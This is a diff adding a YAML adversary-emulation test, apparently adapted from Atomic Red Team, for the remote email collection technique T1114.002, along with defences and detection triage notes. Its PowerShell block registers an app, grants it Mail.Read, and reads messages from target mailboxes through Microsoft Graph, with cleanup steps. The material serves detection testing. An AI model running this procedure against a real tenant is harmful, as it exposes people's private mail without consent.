@@ -1,0 +1,125 @@
+attack_technique: T1114.002
+display_name: 'Email Collection: Remote Email Collection'
+tactics:
+  - collection
+description: Adversaries read mail on servers and cloud services (Exchange, Microsoft 365 through Graph or EWS)
+  with stolen credentials, tokens or applications granted mail permissions.
+defenses:
+  - Admin consent workflow and review of apps holding Mail.* application permissions.
+  - Application access policies that scope mailbox access.
+tests:
+  - id: e0f217ff-1f1e-439b-98eb-4269f00433b0
+    name: App registration granted Mail.Read reads mailboxes through Microsoft Graph
+    description: Registers an application with a self-signed certificate, grants it the Mail.Read application permission,
+      signs in as the app and reads the messages of up to three mailboxes through Microsoft Graph.
+    source:
+      type: art
+      art_guid: 36657d95-d9d6-4fbf-8a31-f4085607bafd
+      art_name: Office365 - Remote Mail Collected
+      changes: The account comes from SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD (ART keeps it in inputs) and the
+        change needs confirm_tenant_change=yes; the app and certificate IDs are saved to a file so cleanup can remove
+        them (ART's cleanup refers to variables that no longer exist, so it never deletes the app, leaving an application
+        with Mail.Read in the tenant); the Graph token is requested as a secure string; only message counts are reported;
+        success checks at least one mailbox was read.
+    platforms:
+      - m365
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      1st_target_mailbox:
+        description: First mailbox to read (lab mailbox). Required.
+        type: string
+        default: ''
+      2nd_target_mailbox:
+        description: Second mailbox to read.
+        type: string
+        default: ''
+      3rd_target_mailbox:
+        description: Third mailbox to read.
+        type: string
+        default: ''
+      confirm_tenant_change:
+        description: Set to yes to create the app registration.
+        type: string
+        default: 'no'
+    dependencies:
+      - check: if ($env:SIMTEST_AZURE_USER -and $env:SIMTEST_AZURE_PASSWORD -and (Get-Module -ListAvailable Az.Accounts)
+          -and (Get-Module -ListAvailable Microsoft.Graph.Applications) -and "#{1st_target_mailbox}") { exit 0 } else
+          { exit 1 }
+        shell: powershell
+        install: Install-Module Az.Accounts, Microsoft.Graph -Scope CurrentUser -Force
+        description: Az.Accounts and Microsoft.Graph are installed, SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD
+          hold an admin who can grant app permissions (lab tenant, no MFA), and a target mailbox is given
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_tenant_change}" -ne "yes") { Write-Error "set confirm_tenant_change=yes to create the app"; exit 1 }
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; exit 1 }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        $tenant = (Get-MgContext).TenantId
+        $cert = New-SelfSignedCertificate -Subject "CN=SimTest T1114.002" -CertStoreLocation "Cert:\CurrentUser\My" -KeyExportPolicy Exportable -KeySpec Signature -KeyLength 2048 -KeyAlgorithm RSA -HashAlgorithm SHA256
+        $graph = Get-MgServicePrincipal -Filter "AppId eq '00000003-0000-0000-c000-000000000000'"
+        $role = $graph.AppRoles | Where-Object Value -eq "Mail.Read"
+        $app = New-MgApplication -DisplayName "SimTest T1114.002 Remote Email Collection" -RequiredResourceAccess @(@{ resourceAppId = $graph.AppId; resourceAccess = @(@{ id = $role.Id; type = "Role" }) }) -KeyCredentials @(@{ Type = "AsymmetricX509Cert"; Usage = "Verify"; Key = $cert.RawData })
+        @{ appObjectId = $app.Id; appId = $app.AppId; thumbprint = $cert.Thumbprint } | ConvertTo-Json | Set-Content "$env:TEMP\simtest-T1114.002.json"
+        $sp = New-MgServicePrincipal -AppId $app.AppId
+        New-MgServicePrincipalAppRoleAssignment -ServicePrincipalId $sp.Id -PrincipalId $sp.Id -ResourceId $graph.Id -AppRoleId $role.Id | Out-Null
+        $targets = @("#{1st_target_mailbox}", "#{2nd_target_mailbox}", "#{3rd_target_mailbox}") | Where-Object { $_ }
+        $ids = @(foreach ($m in $targets) { (Get-MgUser -Filter "mail eq '$m'").Id })
+        Disconnect-MgGraph | Out-Null
+        $read = 0
+        for ($i = 0; $i -lt 12 -and $read -eq 0; $i++) {
+          Start-Sleep -Seconds 15
+          try { Connect-MgGraph -ClientId $app.AppId -TenantId $tenant -CertificateThumbprint $cert.Thumbprint -NoWelcome -ErrorAction Stop } catch { continue }
+          foreach ($u in $ids) { try { $r = Invoke-MgGraphRequest -Uri "https://graph.microsoft.com/v1.0/users/$u/messages?`$top=50&`$select=subject" -Method GET -ErrorAction Stop; Write-Output "$($r.value.Count) message(s) read from mailbox $u"; $read++ } catch { } }
+          Disconnect-MgGraph | Out-Null
+        }
+        if ($read -lt 1) { Write-Error "no mailbox could be read (permission not yet effective or blocked)"; exit 1 }
+        exit 0
+      timeout_seconds: 900
+    success_criteria: The app reads messages from at least one of the mailboxes.
+    cleanup:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1114.002.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1114.002.json" | ConvertFrom-Json
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; return }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        Remove-MgApplication -ApplicationId $s.appObjectId -ErrorAction SilentlyContinue
+        Remove-Item "Cert:\CurrentUser\My\$($s.thumbprint)" -DeleteKey -ErrorAction SilentlyContinue
+        Disconnect-MgGraph | Out-Null
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1114.002.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1114.002.json" | ConvertFrom-Json
+        $pw = ConvertTo-SecureString $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $cred = New-Object PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $pw
+        try { $null = Connect-AzAccount -Credential $cred -Force -ErrorAction Stop } catch { Write-Error "could not sign in: $_"; exit 1 }
+        $token = (Get-AzAccessToken -ResourceTypeName MSGraph -AsSecureString -ErrorAction Stop).Token
+        Connect-MgGraph -AccessToken $token -NoWelcome -ErrorAction Stop
+        $left = Get-MgApplication -ApplicationId $s.appObjectId -ErrorAction SilentlyContinue
+        Disconnect-MgGraph | Out-Null
+        if ($left -or (Test-Path "Cert:\CurrentUser\My\$($s.thumbprint)")) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1114.002.json" -Force
+        exit 0
+    analyst_notes:
+      triage: 'New app registrations and service principals granted Mail.Read or Mail.ReadWrite application permissions
+        (Entra audit log: Add app role assignment), certificate credentials added to apps, and MailItemsAccessed events
+        from those apps.'
+      false_positives: Mail archiving and security products hold Mail.Read; new apps granted it outside change control
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1114/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1114.002/T1114.002.yaml
